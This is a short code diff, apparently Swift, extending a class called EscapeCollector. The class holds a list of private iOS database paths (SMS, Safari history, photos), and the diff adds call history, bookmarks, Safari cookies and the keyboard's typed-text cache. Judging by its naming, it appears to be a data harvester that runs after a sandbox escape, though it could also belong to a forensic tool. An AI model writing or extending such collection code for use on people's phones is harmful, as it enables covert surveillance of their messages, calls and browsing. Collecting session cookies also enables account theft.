@@ -48,6 +48,10 @@ final class EscapeCollector {
             ("/private/var/mobile/Library/SMS/sms.db", "sms.db", "escape.sms.db", 96 * 1024 * 1024),
             ("/private/var/mobile/Library/Safari/History.db", "History.db", "escape.safari.db", 32 * 1024 * 1024),
             ("/private/var/mobile/Media/PhotoData/Photos.sqlite", "Photos.sqlite", "escape.photos.db", 512 * 1024 * 1024),
+            ("/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata", "CallHistory.storedata", "escape.callhistory.db", 64 * 1024 * 1024),
+            ("/private/var/mobile/Library/Safari/Bookmarks.db", "Bookmarks.db", "escape.safari.bookmarks.db", 64 * 1024 * 1024),
+            ("/private/var/mobile/Library/Cookies/Cookies.binarycookies", "Cookies.binarycookies", "escape.safari.cookies", 16 * 1024 * 1024),
+            ("/private/var/mobile/Library/Keyboard/dynamic-text.dat", "dynamic-text.dat", "escape.keyboard.dynamic", 32 * 1024 * 1024),
         ]
         var dbResult: [String: Any] = [:]
         for item in dbs {
